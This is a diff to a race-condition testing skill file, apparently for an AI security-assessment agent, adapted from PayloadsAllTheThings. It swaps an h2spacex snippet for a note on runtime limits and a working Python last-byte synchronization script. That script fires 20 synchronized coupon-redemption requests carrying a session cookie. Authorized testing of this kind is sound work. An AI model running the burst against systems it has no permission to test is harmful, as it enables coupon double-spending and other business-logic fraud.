@@ -1,5 +1,5 @@
 ---
-description: HTTP/2 single-packet, HTTP/1.1 last-byte sync, Turbo-Intruder-style gating, h2spacex, audited in-runtime burst recipes
+description: HTTP/2 single-packet, HTTP/1.1 last-byte sync (Turbo-Intruder gating and a stdlib runtime script), audited in-runtime burst recipes
 skill: race-condition-testing
 source: PayloadsAllTheThings — Race Condition
 source_revision: 3ac27901c711bdf3f5b65a7b1d1820a1f65bd09a
@@ -33,16 +33,12 @@ def handleResponse(req, interesting):
     table.add(req)
 ```
 
-### h2spacex (Python)
+### Runtime availability
 
-```python
-from h2spacex import H2OnePkt
-
-h2_conn = H2OnePkt('https://target.example', len(requests))
-for req in requests:
-    h2_conn.send(req)
-h2_conn.perform()
-```
+Turbo Intruder is a Burp extension, and the runtime image ships no HTTP/2 single-packet library
+(no h2spacex, no `h2`), so the single-packet attack does not run from `kali exec` as shipped. The
+HTTP/1.1 last-byte technique does, from the stdlib script below. A lead that still needs
+single-packet timing goes in `coverage_gaps` naming the technique, never as a negative.
 
 ## HTTP/1.1 Last-Byte Synchronization
 
@@ -81,8 +77,36 @@ seq 1 20 | xargs -P 20 -I{} curl -s -o /dev/null -w "%{http_code}\n" -X POST \
 ```
 
 A curl/xargs burst spreads requests over milliseconds; it finds wide windows only. A negative from
-it is not conclusive: use the HTTP/2 single-packet or HTTP/1.1 last-byte technique above (h2spacex
-or a Turbo-Intruder-style gate) before closing the lead.
+it is not conclusive: run the last-byte script below before closing the lead, and record
+single-packet as a coverage gap when the window is narrower still.
+
+Last-byte synchronization with the runtime's stdlib `python3` (run it as a probe script through
+`vigil assess kali exec … --identity-env A=user_a -- python3 <script>`,
+`agent/skills/write-probe-script/SKILL.md`): every connection sends its request minus the final
+byte, then the final bytes go out back to back.
+
+```python
+import os, socket, ssl
+
+HOST, PATH, N = "target.example", "/api/redeem", 20
+body = b'{"code":"COUPON"}'
+extra = os.environ.get("VIGIL_REQUIRED_HEADERS", "")  # program attribution headers, when declared
+head = (f"POST {PATH} HTTP/1.1\r\nHost: {HOST}\r\n"
+        f"Cookie: {os.environ['VIGIL_COOKIE_A']}\r\n"
+        + "".join(f"{line}\r\n" for line in extra.splitlines() if line)
+        + f"Content-Type: application/json\r\nContent-Length: {len(body)}\r\n"
+        "Connection: close\r\n\r\n")
+req = head.encode() + body
+ctx = ssl.create_default_context()
+socks = [ctx.wrap_socket(socket.create_connection((HOST, 443)), server_hostname=HOST)
+         for _ in range(N)]
+for s in socks:
+    s.sendall(req[:-1])
+for s in socks:
+    s.sendall(req[-1:])
+for s in socks:
+    print(s.recv(4096).split(b"\r\n", 1)[0].decode(errors="replace"))
+```
 
 Prepare N identical requests via curl config file (runtime curl, HTTP/2 multiplexing):
 
